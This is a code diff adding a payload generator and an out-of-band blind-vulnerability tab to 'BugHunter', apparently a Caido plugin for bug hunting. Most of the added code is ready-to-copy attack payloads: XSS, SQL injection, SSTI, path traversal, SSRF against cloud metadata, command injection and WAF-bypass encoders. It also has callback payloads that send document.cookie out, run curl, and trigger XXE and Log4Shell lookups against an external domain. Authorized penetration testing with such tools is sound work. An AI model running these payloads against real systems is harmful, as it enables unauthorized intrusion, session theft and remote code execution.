@@ -263,6 +263,12 @@ function injectStyles() {
     table.bh-q td{border-bottom:1px solid var(--c-border,#2a2a35);padding:7px 8px;vertical-align:top;}
     table.bh-q td:first-child{font-family:ui-monospace,Menlo,monospace;color:var(--c-primary,#6ee7b7);white-space:nowrap;}
     .bh-note{color:var(--c-fg-subtle,#9aa);margin-bottom:14px;}
+    .bh-row{display:flex;gap:16px;align-items:center;flex-wrap:wrap;margin-bottom:12px;}
+    .bh-row label{color:var(--c-fg-subtle,#9aa);font-size:12px;}
+    .bh-row select,.bh-row input{background:var(--c-bg-subtle,#1b1b22);color:var(--c-fg,#e8e8ef);border:1px solid var(--c-border,#2a2a35);border-radius:5px;padding:4px 8px;font-size:13px;}
+    .bh-chk{margin-right:10px;color:var(--c-fg-subtle,#9aa);}
+    .bh-pl{display:flex;justify-content:space-between;align-items:center;gap:10px;padding:6px 10px;border:1px solid var(--c-border,#2a2a35);border-radius:6px;margin-bottom:6px;}
+    .bh-pl code{word-break:break-all;font-family:ui-monospace,Menlo,monospace;}
   `;
   document.head.appendChild(el);
 }
@@ -376,6 +382,99 @@ function buildHttpql() {
 }
 
 // ---------------------------------------------------------------------------
+// ---------------------------------------------------------------------------
+// INTERACTIVE TAB — Payload Engine (context-aware + encoder chains, in-app).
+// This is the browser port of tools/payload-engine/payloadgen.py so you can
+// generate tailored payloads without leaving Caido. Pick a class + context,
+// optionally layer encoders to beat a WAF, then copy.
+// ---------------------------------------------------------------------------
+const ENGINE = {
+  xss: {
+    html: ['<script>alert(1)</script>', '<img src=x onerror=alert(1)>', '<svg onload=alert(1)>'],
+    attribute: ['"><script>alert(1)</script>', '" autofocus onfocus=alert(1) x="', "' onmouseover=alert(1) '"],
+    js: ["';alert(1)//", '";alert(1)//', '</script><script>alert(1)</script>', "'-alert(1)-'"],
+    url: ['javascript:alert(1)', 'data:text/html,<script>alert(1)</script>'],
+    waf: ['<svG oNloAd=alert`1`>', '<img src=x onerror="&#97;lert(1)">', '<math><mtext></mtext><script>alert(1)</script></math>'],
+  },
+  sqli: {
+    string: ["'", "' OR '1'='1'-- -", '" OR "1"="1'],
+    numeric: ['1 OR 1=1', '0 UNION SELECT NULL-- -'],
+    blind: ["' OR SLEEP(5)-- -", "'; WAITFOR DELAY '0:0:5'-- -", "' OR pg_sleep(5)-- -"],
+  },
+  ssti: { detect: ['${7*7}', '{{7*7}}', '<%= 7*7 %>', '#{7*7}'], exploit: ["{{7*'7'}}", '{{config.items()}}'] },
+  lfi: { unix: ['../../../../etc/passwd', 'php://filter/convert.base64-encode/resource=index'], win: ['..\\..\\..\\windows\\win.ini'] },
+  ssrf: { basic: ['http://127.0.0.1/', 'http://localhost/'], cloud: ['http://169.254.169.254/latest/meta-data/'], bypass: ['http://127.1/', 'http://2130706433/', 'http://[::1]/'] },
+  redirect: { url: ['//evil.com', '/\\evil.com', 'https://target.com@evil.com'] },
+  cmdi: { unix: ['; id', '| id', '`id`', '$(id)'], win: ['& whoami', '| whoami'] },
+};
+const ENC = {
+  url: (s) => encodeURIComponent(s),
+  urldouble: (s) => encodeURIComponent(encodeURIComponent(s)),
+  base64: (s) => btoa(unescape(encodeURIComponent(s))),
+  html: (s) => s.replace(/[&<>"'/]/g, (c) => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;','/':'&#47;'}[c])),
+  unicode: (s) => [...s].map((c) => '\\u' + c.charCodeAt(0).toString(16).padStart(4, '0')).join(''),
+  mixcase: (s) => [...s].map((c, i) => (i % 2 ? c.toUpperCase() : c.toLowerCase())).join(''),
+};
+function buildPayloadEngine() {
+  const p = document.createElement("div"); p.className = "bh-panel";
+  const classes = Object.keys(ENGINE);
+  p.innerHTML =
+    `<p class="bh-note">Context-aware payloads with chainable WAF-bypass encoders. Same engine as <code>tools/payload-engine</code>.</p>
+     <div class="bh-row">
+       <label>Class <select id="bh-eng-class">${classes.map((c)=>`<option>${c}</option>`).join("")}</select></label>
+       <label>Context <select id="bh-eng-ctx"></select></label>
+     </div>
+     <div class="bh-row" id="bh-eng-enc"></div>
+     <div id="bh-eng-out"></div>`;
+  const encoders = Object.keys(ENC);
+  p.querySelector("#bh-eng-enc").innerHTML = "Encoders: " +
+    encoders.map((e)=>`<label class="bh-chk"><input type="checkbox" value="${e}"> ${e}</label>`).join("");
+  const classSel = p.querySelector("#bh-eng-class"), ctxSel = p.querySelector("#bh-eng-ctx"), out = p.querySelector("#bh-eng-out");
+  function fillCtx() { ctxSel.innerHTML = Object.keys(ENGINE[classSel.value]).map((c)=>`<option>${c}</option>`).join(""); }
+  function render() {
+    const chain = [...p.querySelectorAll("#bh-eng-enc input:checked")].map((i)=>i.value);
+    let items = ENGINE[classSel.value][ctxSel.value] || [];
+    chain.forEach((e) => { items = items.map((x) => ENC[e](x)); });
+    out.innerHTML = items.map((x)=>`<div class="bh-pl"><code>${esc(x)}</code><button class="bh-copy" data-c="${esc(x)}">copy</button></div>`).join("");
+    out.querySelectorAll(".bh-copy").forEach((b)=>b.addEventListener("click",()=>copyText(b.dataset.c,b)));
+  }
+  classSel.addEventListener("change", () => { fillCtx(); render(); });
+  ctxSel.addEventListener("change", render);
+  p.querySelector("#bh-eng-enc").addEventListener("change", render);
+  fillCtx(); render();
+  return p;
+}
+// ---------------------------------------------------------------------------
+// INTERACTIVE TAB — OOB (blind-vuln) payload generator. Paste your interactsh
+// domain (from `interactsh-client` / tools/oob/listen.sh) and get blind
+// SSRF/XSS/SQLi/RCE/XXE/Log4Shell payloads, each tagged per class.
+// ---------------------------------------------------------------------------
+function buildOOB() {
+  const p = document.createElement("div"); p.className = "bh-panel";
+  p.innerHTML =
+    `<p class="bh-note">Blind-vuln payloads for an out-of-band listener. Run <code>interactsh-client</code> (free public server), paste the domain it prints, and a callback proves the bug.</p>
+     <div class="bh-row"><label>OOB domain <input id="bh-oob-dom" placeholder="c6xxxx.oast.fun" style="width:240px"></label></div>
+     <div id="bh-oob-out"></div>`;
+  const tmpl = (d) => ({
+    "Blind SSRF": [`http://ssrf.${d}/`, `//ssrf.${d}/`],
+    "Blind XSS (stored)": [`"><script src=//bxss.${d}></script>`, `<script>new Image().src='//bxss.${d}/?c='+document.cookie</script>`],
+    "Blind SQLi (MSSQL DNS)": [`'; exec master..xp_dirtree '\\\\sqli.${d}\\a'-- -`],
+    "Blind RCE": [`; curl http://rce.${d}/`, "`ping -c1 rce." + d + "`"],
+    "Blind XXE": [`<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "http://xxe.${d}/">]><r>&x;</r>`],
+    "Log4Shell JNDI": [`\${jndi:ldap://log4j.${d}/a}`],
+  });
+  const dom = p.querySelector("#bh-oob-dom"), out = p.querySelector("#bh-oob-out");
+  function render() {
+    const d = dom.value.trim(); if (!d) { out.innerHTML = '<p class="bh-note">Enter your OOB domain above.</p>'; return; }
+    out.innerHTML = Object.entries(tmpl(d)).map(([k, arr]) =>
+      `<h4 class="bh-h">${esc(k)}</h4>` + arr.map((x)=>`<div class="bh-pl"><code>${esc(x)}</code><button class="bh-copy" data-c="${esc(x)}">copy</button></div>`).join("")).join("");
+    out.querySelectorAll(".bh-copy").forEach((b)=>b.addEventListener("click",()=>copyText(b.dataset.c,b)));
+  }
+  dom.addEventListener("input", render); render();
+  return p;
+}
+
+// ---------------------------------------------------------------------------
 // ENTRYPOINT: Caido calls init(sdk) when the plugin loads.
 // ---------------------------------------------------------------------------
 export function init(sdk) {
@@ -390,6 +489,8 @@ export function init(sdk) {
   tabs.className = "bh-tabs";
   const panels = {
     Payloads: buildPayloads(),
+    "Payload Engine": buildPayloadEngine(),
+    OOB: buildOOB(),
     Methodology: buildMethodology(),
     HTTPQL: buildHttpql()
   };
@@ -415,4 +516,21 @@ export function init(sdk) {
   // Register the page and a sidebar entry that routes to it.
   sdk.navigation.addPage("/bughunter", { body: root });
   sdk.sidebar.registerItem("BugHunter", "/bughunter", { icon: "fas fa-bug" });
+
+  // Best-effort: add a right-click command "Open BugHunter" on request rows.
+  // Wrapped in try/catch because the command/menu SDK surface can differ
+  // between Caido versions — if it's unavailable, the page still works.
+  try {
+    if (sdk.commands && sdk.commands.register) {
+      sdk.commands.register("bughunter.open", {
+        name: "Open BugHunter",
+        run: () => sdk.navigation.goTo("/bughunter"),
+      });
+      if (sdk.menu && sdk.menu.registerItem) {
+        sdk.menu.registerItem({ type: "RequestRow", commandId: "bughunter.open", leadingIcon: "fas fa-bug" });
+      }
+    }
+  } catch (e) {
+    (sdk.console && sdk.console.log ? sdk.console.log : console.log)("BugHunter: menu registration skipped (" + e + ")");
+  }
 }
